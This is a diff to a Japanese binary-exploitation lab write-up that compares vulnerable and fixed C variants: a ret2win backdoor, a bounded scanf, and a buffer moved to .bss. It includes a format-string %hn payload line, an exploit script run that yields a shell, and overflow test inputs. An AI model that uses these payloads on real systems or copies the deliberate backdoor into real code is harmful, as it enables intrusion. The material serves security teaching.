@@ -918,16 +918,17 @@ payload = b"%83c%15$hn" + b"%17670c%14$hn" + 埋め + p64(g_flag) + p64(g_flag+2
 | パターン | 違い | 結果 |
 | --- | --- | --- |
 | [`hello_win.c`](./hello_win.c) | `system("/bin/sh")` を呼ぶバックドア `win()` を追加（カナリア/PIE 無効でビルド） | **ret2win**：リターンアドレスを `win` に向けるだけ。`levels_x64/lv07_ret2win.py` で対話シェル |
-| [`hello_safe.c`](./hello_safe.c) | `scanf("%s")` → `scanf("%255s")`（正しい修正） | 5000 バイト入れても切り詰められ、**溢れない**（防御成功） |
-| [`hello_global.c`](./hello_global.c) | `buf` をグローバル(.bss)に移動 | カナリアは**スタックの配列専用**なので付かない。溢れても `stack smashing` ではなく **SIGSEGV** |
+| [`hello_safe.c`](./hello_safe.c) | `scanf("%s")` → `scanf("%255s")`（正しい修正） | 300/4096 バイトでも **1 回の読み取りは 255 文字**で切り詰め（出力は複数行に割れる）、exit 0（`levels_x64/lv08_safe.py`） |
+| [`hello_global.c`](./hello_global.c) | `buf` をグローバル(.bss)に移動 | カナリアは**スタックの配列専用**なので付かない。300/4096/5000 バイトは **exit 0 で落ちない**。20000 バイトで隣を壊して `malloc(): corrupted top size` で abort（`levels_x64/lv09_global.py`） |
 | `gets(buf)` | 危険関数 `gets` を使いたい | **GCC 15 / C23 がコンパイル拒否**（言語側で根絶済み） |
 
 ```console
 $ make hello_win && ./exploit_x64.py --level Lv7
 [+] ... PWNED_RET2WIN / uid=... / SHELL_VIA_RET2WIN / win() 到達 & シェル: True
 
-$ python3 -c 'print("A"*5000)' | ./hello_safe     # → 正常終了（溢れない）
-$ python3 -c 'print("A"*5000)' | ./hello_global    # → Segmentation fault（カナリア対象外）
+$ python3 -c 'print("A"*5000)' | ./hello_safe     # → 正常終了（1 回の読み取りは 255 文字）
+$ python3 -c 'print("A"*5000)' | ./hello_global    # → 正常終了（落ちない＝溢れていない、ではない）
+$ python3 -c 'print("A"*20000)' | ./hello_global   # → malloc(): corrupted top size で abort（実測）
 ```
 
 > ℹ️ **補足**：ret2win は「PIE/カナリア無効」が前提。デフォルトの PIE 有効なら `win` のアドレスも毎回変わるので、結局リークが要ります。
